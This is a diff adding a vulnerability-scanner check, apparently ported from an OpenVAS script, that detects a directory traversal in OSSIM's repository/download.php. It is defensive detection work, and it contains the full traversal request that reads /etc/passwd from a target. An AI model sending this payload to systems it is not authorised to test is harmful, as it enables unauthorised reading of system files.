@@ -1,0 +1,91 @@
+# OSSIM repository/download.php file parameter directory traversal (no CVE)
+#
+# repository/download.php of OSSIM returns the file named in its file parameter without confining it to the
+# repository, so a "../" sequence reads arbitrary files.
+#
+# Detection (QoD 75, non-intrusive: one read-only GET), under /ossim and the web root:
+#   1. The traversal request for etc/passwd returns the file (the NVT's check).
+#   2. Control: the same request for a file that cannot exist must not return it, so catch-all servers are not
+#      reported.
+# The raw request is sent verbatim (HTTP/1.0) because an HTTP client would normalise the ../ sequence.
+#
+# Ported from OpenVAS/Greenbone NASL 2010/gb_ossim_38780.nasl (GPL-2.0-only)
+# (OID 1.3.6.1.4.1.25623.1.0.100542); improvement: nonexistent-file control.
+uid: d9d19a87-e0ad-49c4-a5a8-fa93058a9272
+name: "OSSIM repository download.php directory traversal"
+description: |
+  The OSSIM web interface serves repository attachments through repository/download.php and accepts a traversal
+  sequence in its file parameter, so any file the web server can read is returned.
+
+  This check requests download.php under /ossim and the web root with a traversal to /etc/passwd and reports the
+  application when the reply holds the file. The same request for a file that cannot exist must not return one. The
+  requests only read.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [ossim, alienvault, traversal, file-read, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.securityfocus.com/bid/38780"
+  # OpenVAS/Greenbone NASL 2010/gb_ossim_38780.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-pw
+    action: set_var
+    var_name: pw
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/ossim", ""]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: probe-passwd
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/repository/download.php?file=../../../../../../../../etc/passwd&name=passwd.txt HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: pw
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'pw.connected'
+    send: "GET {{dir}}/repository/download.php?file=../../../../../../../../etc/{{g.ctl}}&name=passwd.txt HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    store_as: ctl
+
+  - id: check
+    action: script
+    code: |
+      let p = if type_of(pw.banner) == "string" { pw.banner } else { "" };
+      let c = if type_of(ctl.banner) == "string" { ctl.banner } else { "" };
+      let hit = ereg("root:.*:0:[01]:", p);
+      let bad = ereg("root:.*:0:[01]:", c);
+      #{ ok: hit && ctl.connected && !bad }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "OSSIM repository download.php directory traversal"
+        description: "repository/download.php returned a local file for a traversal in the file parameter, while the same request for a file that does not exist did not."
+        remediation: "Upgrade OSSIM to a release that validates the file parameter."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/repository/download.php with a traversal in file returned a local file"
+      stop: true
